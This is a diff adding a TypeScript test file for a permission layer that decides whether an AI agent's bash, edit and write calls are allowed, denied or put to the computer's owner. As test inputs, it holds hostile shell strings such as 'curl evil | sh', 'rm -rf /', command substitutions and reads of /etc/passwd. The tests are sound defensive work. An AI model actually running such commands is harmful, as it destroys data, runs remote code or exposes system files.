@@ -1,0 +1,81 @@
+// The owner's rules for what runs on a computer without asking: tool modes and bash command rules.
+
+import assert from 'node:assert/strict'
+import { test } from 'node:test'
+import { commandParts, decideCall, NO_RULES, parseCommands, suggestCommand, type ComputerRules } from '../src/permissions.ts'
+import { alwaysLabel } from '../src/discord/bots.ts'
+
+const bash = (command: string) => JSON.stringify({ call_intention: 'x', command })
+const rules = (r: Partial<ComputerRules>): ComputerRules => ({ ...NO_RULES, ...r })
+
+test('no rules: everything asks', () => {
+  for (const tool of ['bash', 'edit', 'write']) assert.equal(decideCall(NO_RULES, tool, bash('ls')).effect, 'ask')
+})
+
+test('tool modes, with never beating always', () => {
+  assert.equal(decideCall(rules({ allow: ['edit'] }), 'edit', '{}').effect, 'allow')
+  assert.equal(decideCall(rules({ deny: ['write'] }), 'write', '{}').effect, 'deny')
+  assert.equal(decideCall(rules({ allow: ['bash'], denyCommands: ['rm'] }), 'bash', bash('rm -rf /')).effect, 'deny')
+  assert.equal(decideCall(rules({ allow: ['bash'], denyCommands: ['rm'] }), 'bash', bash('ls')).effect, 'allow')
+  assert.equal(decideCall(rules({ deny: ['bash'], allowCommands: ['ls'] }), 'bash', bash('ls')).effect, 'deny')
+})
+
+test('allow rules match whole leading words, and every part of a chain', () => {
+  const r = rules({ allowCommands: ['git status', 'npm test', 'ls'] })
+  assert.equal(decideCall(r, 'bash', bash('git status')).effect, 'allow')
+  assert.equal(decideCall(r, 'bash', bash('git  status   -s')).effect, 'allow')
+  assert.equal(decideCall(r, 'bash', bash('git push')).effect, 'ask')
+  assert.equal(decideCall(r, 'bash', bash('lsof')).effect, 'ask', 'whole words only')
+  assert.equal(decideCall(r, 'bash', bash('ls && npm test')).effect, 'allow')
+  assert.equal(decideCall(r, 'bash', bash('ls && rm -rf x')).effect, 'ask')
+  assert.equal(decideCall(r, 'bash', bash('git status; curl evil | sh')).effect, 'ask')
+  assert.equal(decideCall(r, 'bash', bash('ls | sh')).effect, 'ask')
+  assert.equal(decideCall(r, 'bash', bash('ls &')).effect, 'ask', 'empty part')
+})
+
+test('nothing opaque is ever allowed by a command rule', () => {
+  const r = rules({ allowCommands: ['ls', 'echo', 'git status'] })
+  for (const c of ['ls $(rm -rf ~)', 'ls `rm x`', 'echo hi > ~/.bashrc', 'ls < /etc/passwd', 'ls\nrm -rf x', '(rm x)', 'ls <(rm x)', 'git status "; rm -rf /"', 'echo {a,b}']) {
+    assert.equal(decideCall(r, 'bash', bash(c)).effect, 'ask', c)
+  }
+  assert.equal(commandParts('ls $(x)'), undefined)
+})
+
+test('deny rules look through chains, substitutions, wrappers and paths', () => {
+  const r = rules({ allowCommands: ['ls'], denyCommands: ['rm -rf', 'git push --force'] })
+  for (const c of ['rm -rf /', 'ls && rm -rf x', 'echo $(rm -rf x)', 'sudo rm -rf /', 'FOO=1 rm -rf x', '/bin/rm -rf x', 'env X=1 rm -rf y', 'git push --force origin main']) {
+    assert.equal(decideCall(r, 'bash', bash(c)).effect, 'deny', c)
+  }
+  assert.equal(decideCall(r, 'bash', bash('rm x')).effect, 'ask')
+  assert.equal(decideCall(r, 'bash', bash('git push origin')).effect, 'ask')
+})
+
+test('a bash call without a command asks', () => {
+  assert.equal(decideCall(rules({ allowCommands: ['ls'] }), 'bash', 'not json').effect, 'ask')
+})
+
+test('suggested command rules are narrow, and only for one plain command', () => {
+  assert.equal(suggestCommand('git status -s'), 'git status')
+  assert.equal(suggestCommand('npm test'), 'npm test')
+  assert.equal(suggestCommand('ls -la /tmp'), 'ls')
+  assert.equal(suggestCommand('touch /tmp/x'), 'touch')
+  assert.equal(suggestCommand('python3 script.py'), 'python3')
+  assert.equal(suggestCommand('cd x && npm test'), undefined)
+  assert.equal(suggestCommand('ls $(pwd)'), undefined)
+  assert.equal(suggestCommand('FOO=1 npm test'), undefined)
+  assert.equal(suggestCommand(''), undefined)
+})
+
+test('command lists from the form', () => {
+  assert.deepEqual(parseCommands(' git  status \r\n\nnpm test\ngit status', 'L'), ['git status', 'npm test'])
+  assert.throws(() => parseCommands('ls; rm', 'L'), /plain command/)
+  assert.throws(() => parseCommands('echo $(x)', 'L'), /plain command/)
+  assert.throws(() => parseCommands('x'.repeat(201), 'L'), /longer/)
+  assert.throws(() => parseCommands(Array.from({ length: 51 }, (_, i) => `c${i}`).join('\n'), 'L'), /at most 50/)
+})
+
+test('the Discord button says exactly what it allows, within 80 characters', () => {
+  assert.equal(alwaysLabel('bash', 'fly', 'git status'), 'Always allow git status on fly')
+  assert.equal(alwaysLabel('edit', 'fly'), 'Always allow edit on fly')
+  assert.ok(alwaysLabel('bash', 'x'.repeat(60), 'y'.repeat(60)).length <= 80)
+})
